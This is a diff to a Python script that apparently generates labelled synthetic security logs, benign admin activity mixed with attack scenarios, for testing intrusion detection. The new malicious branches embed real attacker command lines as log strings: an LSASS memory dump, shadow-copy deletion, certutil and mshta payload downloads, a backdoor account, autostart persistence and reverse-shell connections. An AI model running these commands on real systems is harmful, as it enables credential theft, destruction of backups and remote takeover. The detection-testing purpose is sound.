@@ -7,6 +7,8 @@ from datetime import datetime, timezone
 START = datetime(2026, 12, 1, tzinfo=timezone.utc).timestamp()
 USERS = [f"user{i:02d}" for i in range(40)]
 SPNS = [f"svc_{n}" for n in ("sql", "web", "backup", "sap", "crm", "print", "mail", "wiki", "git", "ci", "erp", "bi")]
+WINHOSTS = ["app01", "files01", "dc01"]
+SERVERS = {"pay-api": "10.10.0.10", "merchant-portal": "10.10.0.20", "recon-db": "10.10.0.30", "support-assistant": "10.10.0.40", "app01": "10.10.0.61", "files01": "10.10.0.62"}
 at = lambda t: datetime.fromtimestamp(t, timezone.utc)
 
 
@@ -34,6 +36,32 @@ def cron(t, user, host):
     return "linux", f'node={host} type=SYSCALL msg=audit({t:.3f}:991): arch=c000003e syscall=257 success=yes auid=1001 comm="tee" exe="/usr/bin/tee" key="cron_persist" AUID="{user}"'
 
 
+def proc(t, user, host, command):
+    return win(t, 4688, host, SubjectUserName=user, NewProcessName=command.split()[0], CommandLine=command)
+
+
+def persist(t, user, host, how, value):
+    if how == "run_key":
+        return win(t, 4657, host, SubjectUserName=user, ObjectName=r"\REGISTRY\MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Run", ObjectValueName="Updater", NewValue=value)
+    if how == "task":
+        return win(t, 4698, host, SubjectUserName=user, TaskName="\\Updater", TaskContent=f"<Command>{value}</Command>")
+    if how == "service":
+        return win(t, 4697, host, SubjectUserName=user, ServiceName="Updater", ServiceFileName=value)
+    source, raw = win(t, 20, host, User=f"LAB\\{user}", Name="Updater", Type="Command Line", Destination=value)      # Sysmon, WMI consumer
+    return source, json.dumps(json.loads(raw) | {"Provider": "Microsoft-Windows-Sysmon"})
+
+
+def unit(t, user, host):
+    return "linux", f'node={host} type=SYSCALL msg=audit({t:.3f}:992): arch=c000003e syscall=257 success=yes auid=1001 comm="tee" exe="/usr/bin/tee" key="systemd_persist" SYSCALL=openat AUID="{user}"'
+
+
+def connect(t, user, host, tool, ip, port):
+    """auditd writes one record with the program and a second one with the address."""
+    stamp = f"node={host} type=%s msg=audit({t:.3f}:{int(t * 1000) % 1000000})"
+    return [("linux", stamp % "SYSCALL" + f': arch=c000003e syscall=42 success=yes auid=1001 comm="{tool}" key="outbound" SYSCALL=connect AUID="{user}"'),
+            ("linux", stamp % "SOCKADDR" + f": saddr=0200 SADDR={{ saddr_fam=inet laddr={ip} lport={port} }}")]
+
+
 def dns(t, ip, name):
     d = at(t)
     return "fortigate", f'date={d:%Y-%m-%d} time={d:%H:%M:%S} tz="+0000" devname="fgt-lab" type="utm" subtype="dns" srcip={ip} dstip=10.10.0.2 qname="{name}"'
@@ -50,7 +78,10 @@ def junk(r, n, alphabet=string.ascii_lowercase + "234567"):
 
 def benign(r, t, ip):
     times = lambda n: sorted(t + r.uniform(0, 290) for _ in range(n))
-    u, kind = r.choice(USERS), r.choice(["office", "nat", "admin", "cdn", "web", "legacy", "arp_glitch"])
+    u, kind = r.choice(USERS), r.choice(["office", "nat", "admin", "cdn", "web", "legacy", "arp_glitch", "winadmin", "linuxops", "quiet", "quiet"])
+    first = r.random() < .5      # half of all administrators log on once, as attackers do, so a logon count proves nothing
+    if kind == "quiet":     # most five-minute windows in real life: one person, a logon or two, maybe a typo
+        return kind, [logon(x, u, ip, r.random() > .35) for x in times(r.randint(1, 3))]
     if kind == "office":
         out = [logon(x, u, ip, r.random() > .35) for x in times(r.randint(1, 7))]
         return kind, out + [tgs(x, u, ip, r.choice(SPNS), False) for x in times(r.randint(0, 5))]
@@ -58,7 +89,7 @@ def benign(r, t, ip):
         return kind, [logon(x, r.choice(USERS), ip, r.random() > .3) for x in times(r.randint(8, 28))]
     if kind == "admin":
         ts, host = times(7), r.choice(["recon-db", "support-assistant"])
-        out = [ssh(ts[0], u, ip, r.random() > .3, host), ssh(ts[1], u, ip, True, host)]
+        out = [ssh(ts[0], u, ip, r.random() > .3, host)] * first + [ssh(ts[1], u, ip, True, host)]
         out += [sudo(x, u, host, "/usr/bin/systemctl restart app") for x in ts[2:2 + r.randint(1, 4)]]
         return kind, out + ([cron(ts[6], u, host)] if r.random() < .3 else [])
     if kind == "cdn":       # hashed asset names look a little like tunnelling
@@ -67,12 +98,26 @@ def benign(r, t, ip):
         return kind, [dns(x, ip, f"{r.choice(['www', 'mail', 'api', 'static', 'login'])}.site{r.randint(1, 9)}.example") for x in times(r.randint(5, 80))]
     if kind == "legacy":    # old application still using RC4
         return kind, [tgs(x, u, ip, s) for x, s in zip(times(4), r.sample(SPNS, r.randint(1, 4)))]
+    if kind == "winadmin":  # installs software; a few management tools really do use encoded commands
+        host, ts = r.choice(WINHOSTS), times(12)
+        out = [logon(ts[0], u, ip, r.random() > .3, host)] * first + [logon(ts[1], u, ip, True, host)]
+        out += [proc(x, u, host, r.choice(["C:\\Windows\\System32\\mmc.exe", "powershell.exe Get-Service", "msiexec.exe /i app.msi", "net user alice"])) for x in ts[2:2 + r.randint(1, 6)]]
+        if r.random() < .5:
+            out += [persist(x, u, host, r.choice(["run_key", "task", "service"]), "C:\\Program Files\\App\\app.exe") for x in ts[9:9 + r.randint(1, 2)]]
+        return kind, out + ([proc(ts[11], u, host, f"powershell.exe -enc {junk(r, 40)}")] if r.random() < .08 else [])
+    if kind == "linuxops":  # deploys services and calls ordinary network ports
+        host, ts = r.choice(["recon-db", "support-assistant"]), times(14)
+        out = [ssh(ts[0], u, ip, r.random() > .3, host)] * first + [ssh(ts[1], u, ip, True, host), sudo(ts[2], u, host, "/usr/bin/systemctl daemon-reload")]
+        out += [unit(x, u, host) for x in ts[3:3 + r.randint(0, 2)]]
+        for x in ts[5:5 + r.randint(0, 7)]:
+            out += connect(x, u, host, r.choice(["curl", "apt", "python3", "psql"]), "10.10.0.30", r.choice([443, 80, 5432, 8080, 9090]))
+        return kind, out + (connect(ts[13], u, host, "nc", "10.10.0.30", 5432) if r.random() < .06 else [])      # a quick port check
     return kind, [arp(x, ip, "10.10.0.20") for x in times(r.randint(1, 3))]
 
 
 def malicious(r, t, ip, kind=None):
     times = lambda n: sorted(t + r.uniform(0, 290) for _ in range(n))
-    u, kind = r.choice(USERS), kind or r.choice(["spray", "roast", "arp", "tunnel", "linux"])
+    u, kind = r.choice(USERS), kind or r.choice(["spray", "roast", "arp", "tunnel", "linux", "winpersist", "shell"])
     if kind == "spray":
         n = r.randint(5, 30)
         return kind, [logon(x, v, ip, False) for x, v in zip(times(n), r.sample(USERS, n))]
@@ -90,6 +135,24 @@ def malicious(r, t, ip, kind=None):
         return kind, ([ssh(x, u, ip, False, host) for x in ts[:n]] + [ssh(ts[n], u, ip, True, host),
                 *(sudo(x, u, host, "/usr/bin/id") for x in ts[n + 1:n + 1 + looks]),
                 sudo(ts[-2], u, host, "/usr/bin/tee /etc/cron.d/sync"), cron(ts[-1], u, host)])
+    if kind == "winpersist":       # a guessed or stolen password, attack commands, then a way back in
+        host, ts = r.choice(WINHOSTS), times(16)
+        out = [logon(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [logon(ts[7], u, ip, True, host)]
+        out += [proc(x, u, host, r.choice([f"powershell.exe -nop -enc {junk(r, 60)}", "rundll32.exe comsvcs.dll, MiniDump 612 C:\\t.dmp full", "vssadmin.exe delete shadows /all",
+                "certutil.exe -urlcache -f http://10.20.0.9/a a.exe", "net.exe user support P4ss /add"])) for x in ts[8:8 + r.randint(0, 3)]]
+        return kind, out + [persist(x, u, host, r.choice(["run_key", "task", "service", "wmi"]), "C:\\Users\\Public\\a.exe") for x in ts[12:12 + r.randint(1, 3)]]
+    if kind == "shell":            # a reverse shell, sometimes with a systemd unit to keep it
+        host, ts = r.choice(["recon-db", "support-assistant"]), times(16)
+        out = [ssh(x, u, ip, False, host) for x in ts[:r.randint(0, 6)]] + [ssh(ts[7], u, ip, True, host)]
+        for x in ts[8:8 + r.randint(1, 3)]:
+            out += connect(x, u, host, r.choice(["bash", "sh", "nc", "python3"]), "10.20.0.66", r.choice([4444, 1337, 9001, 443, r.randint(20000, 60000)]))
+        return kind, out + ([unit(ts[14], u, host)] if r.random() < .5 else [])
+    if kind == "drift_persist":    # unseen variant: valid password, one autostart entry, a tool that is on no list
+        host, ts = r.choice(WINHOSTS), times(3)
+        return kind, [logon(ts[0], u, ip, True, host), proc(ts[1], u, host, "mshta.exe http://10.20.0.9/a.hta"), persist(ts[2], u, host, r.choice(["run_key", "task", "service", "wmi"]), "C:\\Users\\Public\\b.exe")]
+    if kind == "drift_shell":      # unseen variant: valid password, a different tool, and port 443 to blend in
+        host, ts = r.choice(["recon-db", "support-assistant"]), times(2)
+        return kind, [ssh(ts[0], u, ip, True, host), *connect(ts[1], u, host, r.choice(["perl", "ruby"]), "10.20.0.66", 443)]
     if kind == "drift_tunnel":     # unseen variant: short dictionary words, slow
         words = "blue river stone cloud maple tiger lunar piano amber delta ocean vivid".split()
         return kind, [dns(x, ip, f"{r.choice(words)}{r.choice(words)}{r.randint(1, 99)}.news.example") for x in times(r.randint(8, 16))]
@@ -134,6 +197,20 @@ def campaign(r, t, ip, kind):
         return out + [ssh(t + 30 * 3600, users[0], ip, True, "recon-db")]
     if kind == "floor_spray":
         return [logon(x, u, ip, False) for x, u in zip(every(200, 300, 72), r.sample(USERS, 40))]
+    if "lateral" in kind:              # from machine to machine, with a different account each time
+        gap = {"lateral": (5, 45), "held_out_lateral": (40, 75), "floor_lateral": (300, 600)}[kind]
+        x, here, out = t + 3 * 86400, ip, []
+        if kind == "held_out_lateral":  # Windows, after three days of ordinary traffic between the same machines
+            out = [logon(t + d * 86400 + r.uniform(0, 3e4), u, f"10.20.8.{n}", True, h) for d in range(4) for n, (h, u) in enumerate(zip(SERVERS, USERS))]
+        for h in r.sample(sorted(SERVERS), 3):
+            u = r.choice(USERS)
+            out.append(logon(x, u, here, True, h) if kind == "held_out_lateral" else ssh(x, u, here, True, h))
+            x, here = x + r.uniform(*gap) * 60, SERVERS[h]
+        return out
+    if kind == "day_users":            # each person uses one to three servers directly
+        return [logon(t + d * 86400 + r.uniform(0, 3e4), u, f"10.20.8.{n}", True, h) for n, u in enumerate(USERS[:20]) for h in r.sample(sorted(SERVERS), r.randint(1, 3)) for d in range(3)]
+    if kind == "day_jump":             # the same administrator takes the same route through a jump host every day
+        return [log for d in range(4) for log in (ssh(t + d * 86400 + 60, "user01", ip, True, "support-assistant"), ssh(t + d * 86400 + r.uniform(300, 3000), "user01", SERVERS["support-assistant"], True, "recon-db"))]
     if kind == "day_nat":              # shared address: most people get in, about one in ten gives up
         out = []
         for u in r.sample(USERS, r.randint(15, 40)):
@@ -152,8 +229,8 @@ def campaign(r, t, ip, kind):
     raise ValueError(kind)
 
 
-SLOW_ATTACKS = ("slow_tunnel", "held_out_tunnel", "floor_tunnel", "slow_spray", "held_out_spray", "floor_spray")
-SLOW_BENIGN = ("day_nat", "day_stale", "day_web", "day_reverse", "day_cdn_shared", "day_cdn_alone")
+SLOW_ATTACKS = ("slow_tunnel", "held_out_tunnel", "floor_tunnel", "slow_spray", "held_out_spray", "floor_spray", "lateral", "held_out_lateral", "floor_lateral")
+SLOW_BENIGN = ("day_nat", "day_stale", "day_web", "day_reverse", "day_cdn_shared", "day_cdn_alone", "day_users", "day_jump")
 
 
 def scenarios(t=START + 3000):
